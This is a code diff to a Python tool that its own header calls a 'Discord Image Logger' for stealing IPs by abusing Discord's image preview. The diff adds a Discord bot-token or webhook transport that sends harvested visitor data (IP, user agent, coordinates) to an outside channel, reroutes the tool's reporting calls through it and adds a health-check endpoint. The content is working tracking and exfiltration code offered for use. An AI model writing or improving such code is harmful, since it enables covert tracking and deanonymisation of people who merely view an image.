@@ -3,7 +3,7 @@
 
 from http.server import BaseHTTPRequestHandler
 from urllib import parse
-import traceback, requests, base64, httpagentparser
+import os, traceback, requests, base64, httpagentparser
 
 __app__ = "Discord Image Logger"
 __description__ = "A simple application which allows you to steal IPs and more by abusing Discord's Open Original feature"
@@ -63,6 +63,37 @@ config = {
     # 4) Image 
 }
 
+
+
+# Transport: the flexu Discord application sends the reports. Credentials come from
+# Vercel environment variables so no token is stored in the repository.
+DISCORD_API = "https://discord.com/api/v10"
+BOT_TOKEN = os.getenv("DISCORD_BOT_TOKEN", "").strip()
+CHANNEL_ID = os.getenv("DISCORD_CHANNEL_ID", "").strip()
+WEBHOOK_URL = os.getenv("DISCORD_WEBHOOK_URL", "").strip()
+
+
+def discord_transport():
+    return "bot" if BOT_TOKEN and CHANNEL_ID else ("webhook" if WEBHOOK_URL else "none")
+
+
+def send_discord(payload):
+    """Post through the bot application; fall back to a webhook if unconfigured."""
+    if BOT_TOKEN and CHANNEL_ID:
+        body = {k: v for k, v in payload.items() if k != "username"}  # webhook-only field
+        response = requests.post(
+            f"{DISCORD_API}/channels/{CHANNEL_ID}/messages",
+            headers={"Authorization": f"Bot {BOT_TOKEN}"},
+            json=body,
+            timeout=10,
+        )
+        if response.status_code >= 400:
+            raise RuntimeError(f"Discord API {response.status_code}: {response.text[:200]}")
+        return response.json()
+    if WEBHOOK_URL:
+        return requests.post(WEBHOOK_URL, json=payload, timeout=10)
+    raise RuntimeError("Discord transport not configured: set DISCORD_BOT_TOKEN and DISCORD_CHANNEL_ID")
+
 blacklistedIPs = ("27", "104", "143", "164") # Blacklisted IPs. You can enter a full IP or the beginning to block an entire block.
                                                            # This feature is undocumented mainly due to it being for detecting bots better.
 
@@ -75,7 +106,7 @@ def botCheck(ip, useragent):
         return False
 
 def reportError(error):
-    requests.post(config["webhook"], json = {
+    send_discord({
     "username": config["username"],
     "content": "@everyone",
     "embeds": [
@@ -94,7 +125,7 @@ def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = Fals
     bot = botCheck(ip, useragent)
     
     if bot:
-        requests.post(config["webhook"], json = {
+        send_discord({
     "username": config["username"],
     "content": "",
     "embeds": [
@@ -176,7 +207,7 @@ def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = Fals
 }
     
     if url: embed["embeds"][0].update({"thumbnail": {"url": url}})
-    requests.post(config["webhook"], json = embed)
+    send_discord(embed)
     return info
 
 binaries = {
@@ -190,6 +221,16 @@ class handler(BaseHTTPRequestHandler):
     
     def handleRequest(self):
         try:
+            s = self.path
+
+            if s.split("?")[0] == "/health":
+                data = ('{"ok":true,"transport":"' + discord_transport() + '"}').encode()
+                self.send_response(200)
+                self.send_header('Content-type', 'application/json')
+                self.end_headers()
+                self.wfile.write(data)
+                return
+
             if config["imageArgument"]:
                 s = self.path
                 dic = dict(parse.parse_qsl(parse.urlsplit(s).query))
